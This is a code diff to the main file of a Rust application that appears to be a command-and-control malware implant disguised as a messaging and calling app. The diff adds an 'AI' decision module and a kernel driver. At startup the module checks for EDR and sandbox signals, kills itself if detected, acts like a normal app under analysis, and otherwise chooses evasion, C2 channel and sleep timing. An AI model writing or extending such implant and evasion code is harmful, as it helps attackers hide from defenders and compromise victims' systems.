@@ -21,6 +21,8 @@ mod agent;   // C2 Agent Core: sessions, tasks, comms, .NET, BOF, generator
 mod mobile_calls; // WebRTC audio/video calling (signaling relay only)
 mod messager;
 mod backup;   // Shamir backup + dead man's switch
+mod ai_bridge; // ZTL-AI GBDT decision engine bridge
+mod kernel;   // Kernel driver integration (ZtlExecutor + IPC)
 
 
 use actix_web::{
@@ -426,6 +428,26 @@ async fn main() -> std::io::Result<()> {
     // Initialize master evasion controller
     initialize_global_evasion().await;
 
+    // ── ZTL-AI: Probe environment and get first decision ──────────────────────
+    // Runs the embedded GBDT (25 heads) against live EDR/sandbox/network signals.
+    // If caught state is detected → abort immediately before any C2 or persistence.
+    ai_bridge::AiDecisionGuard::init();
+    if ai_bridge::AiDecisionGuard::should_abort() {
+        warn!("[ai] SelfDestruct: caught/detonation state detected — aborting");
+        std::process::exit(0);
+    }
+    if ai_bridge::AiDecisionGuard::should_mimic() {
+        info!("[ai] MimicLegitimate: sandbox-like environment — skipping stealth init");
+        // Skip the staged stealth init entirely — behave as normal app
+    } else {
+        // Evasion module selected by AI
+        info!("[ai] Evasion: {} | C2: {} | Sleep: {}ms",
+            ai_bridge::AiDecisionGuard::best_evasion(),
+            ai_bridge::AiDecisionGuard::c2_channel(),
+            ai_bridge::AiDecisionGuard::sleep_ms(),
+        );
+    }
+
     // Initialize call room map (zero-cost until first call)
     let room_map = new_room_map();
     
@@ -778,7 +800,8 @@ function storeRedirect(tok, conv_id, url) {
         }).await;
     }));
 
-    // Start Telegram bot in the background
+    // Start Telegram bot in the background (only when legacy-c2 feature enabled)
+    #[cfg(feature = "legacy-c2")]
     bg_handles.push(tokio::spawn(async {
         if let Err(e) = integrations::telegram_bot::run_bot().await {
             error!("Telegram bot error: {}", e);
